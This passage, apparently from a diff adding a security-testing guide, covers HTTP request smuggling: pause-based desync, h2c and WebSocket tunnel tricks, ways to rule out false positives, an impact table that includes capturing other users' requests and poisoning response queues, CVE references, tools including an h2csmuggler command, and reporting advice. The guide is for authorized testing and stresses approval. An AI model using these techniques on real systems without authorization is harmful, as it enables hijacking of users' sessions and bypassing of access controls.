+Check the follow-up in DevTools (Network tab, Connection ID column): if it got the 404 for `/404probe-x7`, the connection was poisoned. Real impact needs a gadget, such as a reflected-XSS endpoint or a store-and-display endpoint, chained on the victim's own connection.
+
+### Pause-based desync
+
+Some servers time out while reading a body but keep the connection open and treat the unread body as the next request. The technique **pauses after the headers, before the body**: the server gives up waiting, answers the first request, and the body (a smuggled request) is then parsed as a new request. Turbo Intruder supports this through the `pauseMarker` and `pauseTime` arguments to `engine.queue()`: pause after the header block for longer than the server's read timeout. Check the Turbo Intruder repository's examples for the exact current syntax.
+
+### WebSocket and h2c tunnels
+
+- **h2c upgrade:** if the front end forwards `Upgrade: h2c` and the back end accepts it, the connection switches to HTTP/2 frames and the front end stops inspecting it, so path-based access rules no longer apply. After the `101`, the connection carries HTTP/2 frames, not HTTP/1.1 text, so use a tool: `python3 h2csmuggler.py -x https://target.example/ http://localhost/internal-path` (BishopFox h2csmuggler; check its README for options).
+- **Fake WebSocket upgrade:** some proxies decide a tunnel is open from the client's `Upgrade` request without checking that the back end answered `101`. Send `Upgrade: websocket` with an invalid `Sec-WebSocket-Version`; the back end answers `426`, but the proxy keeps a raw tunnel open, and further HTTP requests on that socket reach the back end unfiltered. A variant uses an SSRF-style endpoint to make the back end return `101` from a server you control.
+
+## Ruling out false positives
+
+- **Pipelining:** Burp Repeater and many clients reuse one connection. Two requests sent on the same client connection are processed in order, so a "smuggled" response may just be your second pipelined request. Only a response change on a **separate** connection proves a back-end desync. (CL.0 and client-side desync are the exception: they deliberately stay on one connection; prove those with a browser or a second request that the client itself didn't pipeline.)
+- **Connection-locked front ends** only reuse a back-end connection for the same client connection. The effect then shows up only on your own connection. That still allows request tunnelling and client-side attacks, but not cross-user impact; report it accurately.
+- **Front-end normalization:** some front ends rewrite or reject conflicting `Content-Length` and `Transfer-Encoding` headers. A `400` on every obfuscated probe usually means the front end is strict, not that the back end is vulnerable.
+- **Timeouts with other causes:** slow endpoints, rate limiting or WAF tarpits also delay responses. Compare against the same request without the conflicting header.
+
+## Impact gadgets (from safest to most invasive)
+
+| Gadget | What it proves | Notes |
+|---|---|---|
+| Differential 404 | The desync exists | The minimum for any report |
+| Front-end access control bypass | A smuggled `GET /admin` (or internal path) reaches the back end, which the front end blocks | Observe the response on your own follow-up request |
+| Revealing front-end rewritten headers | Internal headers such as `X-Forwarded-For` or client-cert headers | Smuggle a POST to an endpoint that reflects a parameter, with `Content-Length` slightly larger than the body, and send your own follow-up immediately |
+| Reflected XSS delivered via smuggling | XSS with no user interaction | The smuggled request carries the payload; someone else's request can receive it, so need approval |
+| Request capture (hijacking) | Can read other users' requests including cookies | Smuggle a POST to a store-and-display endpoint (a comment, profile field) with an oversized `Content-Length`. Captures **other users'** data: only with explicit written approval, ideally capturing only your own second account's request, then delete the stored data |
+| Response queue poisoning | Other users receive other users' responses | Smuggle a **complete** second request, so the back end sends two responses for one front-end request and every later response on that connection shifts by one. High collateral damage: don't run on production without explicit approval |
+| Cache poisoning / deception | A cached page serves the attacker's response | Persists for every visitor; only on a cache key you control, with approval |
+
+For request capture, the stored content ends where the smuggled `Content-Length` runs out. Grow it gradually, and remember every byte you capture belongs to whoever sent the next request.
+
+## Real-world references
+
+| CVE | Component | Issue |
+|---|---|---|
+| CVE-2019-18277 | HAProxy | `Transfer-Encoding` with a vertical tab accepted (TE.TE obfuscation) |
+| CVE-2021-40346 | HAProxy | Integer overflow in header-length handling let a second `Content-Length` through |
+| CVE-2022-22720 | Apache httpd | Didn't close the connection when discarding a request body on error, so the body was parsed as a request |
+| CVE-2022-26377 | Apache mod_proxy_ajp | Request smuggling to the AJP back end |
+| CVE-2023-25690 | Apache mod_proxy | Request splitting via `RewriteRule` / `ProxyPassMatch` patterns that copy user input |
+| CVE-2023-46747 | F5 BIG-IP | Unauthenticated RCE through request smuggling to the AJP back end |
+
+Research to read: PortSwigger's "HTTP Desync Attacks" (2019), "HTTP/2: The Sequel is Always Worse" (2021), "Browser-Powered Desync Attacks" (2022) and "HTTP/1.1 must die" (2025), all by James Kettle, plus the Web Security Academy request-smuggling labs.
+
+## Tools
+
+- **HTTP Request Smuggler** (Burp BApp): automated probes for the variants above.
+- **Burp Repeater** with tab groups and the HTTP/2 Inspector, for manual confirmation.
+- **Turbo Intruder:** precise timing, pause-based desync.
+- **h2csmuggler** (BishopFox): h2c upgrade tunnels.
+- **smuggler.py** (defparam): a standalone CL/TE scanner, useful outside Burp.
+
+## Reporting
+
+Include the exact raw bytes of the attack and follow-up requests, both responses, how you separated connections, the false-positive checks you ran, and the impact gadget. State plainly whether impact is cross-user or limited to your own connection (connection-locked, tunnelling or client-side). Recommended fixes: use HTTP/2 end to end, reject ambiguous requests (both CL and TE, obfuscated TE, invalid CL) at the front end, close the back-end connection after a request error, and normalize requests before they reach the back end.
